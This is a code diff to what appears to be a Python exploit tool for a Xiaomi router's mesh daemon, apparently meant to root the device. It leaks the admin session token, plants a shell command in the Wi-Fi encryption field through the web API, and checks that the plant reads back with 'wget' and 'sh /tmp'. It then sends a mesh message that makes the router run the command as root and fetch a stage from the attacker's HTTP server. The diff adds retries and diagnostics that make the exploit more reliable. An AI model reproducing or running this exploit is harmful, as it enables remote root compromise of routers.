@@ -131,7 +131,37 @@ def _q_pass(ident: bytes) -> bytes:
         hmac.new(b"q" + MESH_KEY[1:], ident, hashlib.sha256).digest()
     )
 
-def _tls_connect(host, port=MESH_PORT, timeout=20.0, retries=4):
+# ---- Mesh 会话槽位退避参数（对齐上游 xiaomi-openwrt-install 的硬件实测值）----
+# cab_meshd 的连接槽位在 TCP 关闭后不会立即释放，且繁忙时表现为挂起/EOF 而不是 refuse，
+# 因此必须用足够长的退避重试。上游 install.py 在 RD03v2 2.0.28 上实测需要连续
+# 三次 SSLEOFError、约 45 秒后的第四次握手才成功，故此处采用 4 次 × 15 秒。
+MESH_TLS_RETRIES = 4
+MESH_TLS_BACKOFF = 15.0
+# 泄漏凭据那条连接关闭后，主动等待一段间隔再发起触发连接，避免撞上刚释放的槽位
+MESH_SLOT_COOLDOWN = 15.0
+# 触发环节整体重试次数（网络抖动 / 槽位竞争的兜底）
+TRIGGER_ATTEMPTS = 2
+
+# 诊断信息：最后一次 socket 异常，失败时原样展示给用户
+LAST_SOCKET_ERROR = None
+
+
+def _note_socket_error(stage, exc):
+    """记录并打印 socket 层异常，供失败时判断是“槽位忙”还是“端口没开”。"""
+    global LAST_SOCKET_ERROR
+    LAST_SOCKET_ERROR = f"{stage}: {type(exc).__name__}: {exc}"
+    print(f"    [{stage}] {type(exc).__name__}: {exc}")
+
+
+def _tls_connect(host, port=MESH_PORT, timeout=20.0, retries=None, backoff=None):
+    """建立到 cab_meshd 的 TLS 连接。
+
+    守护进程的连接槽位很少，繁忙时不会拒绝而是挂起/发 EOF，所以连接失败通通常
+    意味着“稍后重试”而非“端口没监听”，必须使用足够长的退避（15 秒量级）。
+    """
+    retries = MESH_TLS_RETRIES if retries is None else retries
+    backoff = MESH_TLS_BACKOFF if backoff is None else backoff
+
     ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
     ctx.check_hostname = False
     ctx.verify_mode = ssl.CERT_NONE
@@ -139,14 +169,28 @@ def _tls_connect(host, port=MESH_PORT, timeout=20.0, retries=4):
         ctx.set_ciphers("ALL:@SECLEVEL=0")
     except ssl.SSLError:
         pass
+
+    last_exc = None
     for i in range(retries):
         try:
-            return ctx.wrap_socket(socket.create_connection((host, port), timeout=timeout))
-        except (TimeoutError, socket.timeout, ssl.SSLError, OSError) as e:
+            sock = ctx.wrap_socket(
+                socket.create_connection((host, port), timeout=timeout))
+            if i > 0:
+                print(f"    (TLS 第 {i+1}/{retries} 次握手成功)")
+            return sock
+        except (TimeoutError, socket.timeout, ssl.SSLError, ssl.SSLEOFError,
+                ConnectionResetError, OSError) as e:
+            last_exc = e
+            _note_socket_error(f"TLS {i+1}/{retries}", e)
             if i == retries - 1:
-                raise RuntimeError(f"TLS 连接 {host}:{port} 失败: {e}")
-            print(f"    (TLS 连接槽忙，等待 5 秒后重试 {i+1}/{retries}...)")
-            time.sleep(5)
+                break
+            print(f"    (连接槽位大概率仍被占用，等待 {int(backoff)} 秒后重试...)")
+            time.sleep(backoff)
+    raise RuntimeError(
+        f"TLS 连接 {host}:{port} 在 {retries} 次尝试后仍失败: "
+        f"{type(last_exc).__name__}: {last_exc}\n"
+        f"    提示：SSLEOFError / ConnectionResetError 表示 cab_meshd 槽位繁忙"
+        f"（稍后重试即可）；ConnectionRefusedError 才表示 19553 未监听。")
 
 def _send_auth(sock, ident: bytes):
     b = bytearray(0xA4)
@@ -354,25 +398,44 @@ class StagerServer(http.server.BaseHTTPRequestHandler):
     def log_message(self, format, *args):
         pass
 
-def trigger_rce(host, ident=b"ota0001", timeout=20.0, settle=4.0):
-    s = _tls_connect(host, timeout=timeout)
-    _send_auth(s, ident)
-    time.sleep(1.0)
-    _send_running(s)
-    time.sleep(1.5)
-    s.settimeout(2.0)
-    try:
-        s.recv(4096)
-    except Exception:
-        pass
-    b = bytearray(0x110)
-    b[0] = 1
-    s.sendall(_hdr(7, len(b)) + bytes(b))
-    time.sleep(settle)
-    try:
-        s.close()
-    except OSError:
-        pass
+def trigger_rce(host, ident=b"ota0001", timeout=20.0, settle=4.0, port=MESH_PORT):
+    """发送 Type-4 → Type-5 → Type-7，驱动 cap_init 读取被投毒的 UCI 并以 root 执行。
+
+    注意：本函数会单独建立一条 TLS 连接（与上游 install.py 的已验证实现一致，
+    它并非复用取凭据那条连接）。在调用前应保证上一次 mesh 连接已关闭足够久，
+    否则会撞上 cab_meshd 尚未释放的连接槽位。
+    """
+    last_exc = None
+    for attempt in range(1, TRIGGER_ATTEMPTS + 1):
+        try:
+            s = _tls_connect(host, port=port, timeout=timeout)
+            _send_auth(s, ident)
+            time.sleep(1.0)
+            _send_running(s)
+            time.sleep(1.5)
+            s.settimeout(2.0)
+            try:
+                s.recv(4096)
+            except (socket.timeout, ssl.SSLWantReadError, OSError):
+                pass
+            b = bytearray(0x110)
+            b[0] = 1
+            s.sendall(_hdr(7, len(b)) + bytes(b))
+            print("[+] Type-7 已发送 (cap_init → mimesh_init eval)")
+            time.sleep(settle)
+            try:
+                s.close()
+            except OSError:
+                pass
+            return True
+        except Exception as e:
+            last_exc = e
+            _note_socket_error(f"触发 第 {attempt}/{TRIGGER_ATTEMPTS} 次", e)
+            if attempt < TRIGGER_ATTEMPTS:
+                print(f"    (触发未送达，等待 {int(MESH_TLS_BACKOFF)} 秒后重试...)")
+                time.sleep(MESH_TLS_BACKOFF)
+    print(f"[-] Type-7 触发未成功送达: {type(last_exc).__name__}: {last_exc}")
+    return False
 
 def execute_remote_payload(host, local_ip, payload_content):
     port = 8123
@@ -385,6 +448,21 @@ def execute_remote_payload(host, local_ip, payload_content):
 
     print("\n[+] 步骤 3/4: 提取管理凭据并触发漏洞注入...")
     stok = leak_admin_stok(host)
+
+    # ---- 以下三次 HTTP 往返同时承担两个作用 ----
+    # 1) 校验 CAP 注入通道处于可触发状态 (netmode=0)，不满足就别浪费一次性触发；
+    # 2) 与上一次 mesh 连接拉开时间间隔，等待 cab_meshd 释放连接槽位。
+    netmode = None
+    try:
+        nm = http_json(f"http://{host}/cgi-bin/luci/;stok={stok}/api/xqnetwork/get_netmode")
+        netmode = nm.get("netmode")
+        print(f"[*] 当前工作模式 netmode={netmode}")
+    except Exception as e:
+        print(f"[!] 读取 netmode 失败（不阻断流程）: {e}")
+    if netmode not in (None, 0):
+        print(f"[-] netmode={netmode} 不是可触发状态（预期 0）。")
+        print("    这通常意味着路由器已完成过向导配置，请长按 Reset 恢复出厂后重试。")
+        return
 
     ssid24, ssid5 = "MiWiFi", "MiWiFi"
     try:
@@ -408,15 +486,52 @@ def execute_remote_payload(host, local_ip, payload_content):
     http_json(f"http://{host}/cgi-bin/luci/;stok={stok}/api/xqnetwork/set_wifi_without_restart", {
         "wifiIndex": "2", "ssid": ssid5, "pwd": "meshpoc12345", "encryption": p_exec
     })
-    print("[+] 注入指令已写入，发送 Type-7 信号触发底层 root 权限执行...")
+    print("[+] 注入指令已写入，回读校验...")
 
-    trigger_rce(host)
+    # 回读确认注入串真的落在 UCI 里，避免“白发一次 Type-7” (一次性触发不可回退)
+    planted = 0
+    try:
+        chk = http_json(f"http://{host}/cgi-bin/luci/;stok={stok}/api/xqnetwork/wifi_detail_all")
+        for w in chk.get("info", []):
+            enc = w.get("encryption", "") or ""
+            if "wget" in enc or "sh /tmp" in enc:
+                planted += 1
+    except Exception:
+        pass
+    if planted < 2:
+        print(f"[-] 注入回读只命中 {planted}/2，载荷可能被 hackCheck 过滤。")
+        print("    已中止，未发送 Type-7（一次性触发已被保留，可重试）。")
+        return
+    print("[+] 回读校验通过 (2/2)")
 
-    print("[*] 正在等待路由器请求并执行操作脚本...")
-    for _ in range(15):
-        if StagerServer.triggered:
-            break
-        time.sleep(1)
+    # 连接间隔对齐：等上一次 mesh 连接彻底释放槽位后再触发
+    print(f"[*] 等待 {int(MESH_SLOT_COOLDOWN)} 秒，让 cab_meshd 释放连接槽位...")
+    time.sleep(MESH_SLOT_COOLDOWN)
+    print("[+] 发送 Type-7 信号触发底层 root 权限执行...")
+
+    fired = trigger_rce(host)
+
+    if fired:
+        print("[*] 正在等待路由器请求并执行操作脚本...")
+        for _ in range(30):
+            if StagerServer.triggered:
+                break
+            time.sleep(1)
+
+    # ---- 诊断输出：无论成功与否都给出可反馈的关键结论 ----
+    print("\n[*] 触发诊断：")
+    print(f"    Type-7 是否成功送达: {'是' if fired else '否'}")
+    print(f"    路由器是否发起过 GET /s: {'是' if StagerServer.triggered else '否'}")
+    if LAST_SOCKET_ERROR:
+        print(f"    最后一次 socket 异常: {LAST_SOCKET_ERROR}")
+    else:
+        print("    最后一次 socket 异常: 无（连接全程正常）")
+    if fired and not StagerServer.triggered:
+        print("    → Type-7 已送达但设备未回连载荷，通常是设备侧 eval/网络异常；")
+        print("      请检查本机防火墙是否放行 8123，并确认电脑与路由器同网段。")
+    elif not fired:
+        print("    → Type-7 未送达，属连接槽位竞争。请直接重跑本脚本（无需恢复出厂）；")
+        print("      若连续两次都失败，再考虑恢复出厂重试。")
 
 def do_unlock(host, local_ip):
     print("\n【设置 Root 密码】")
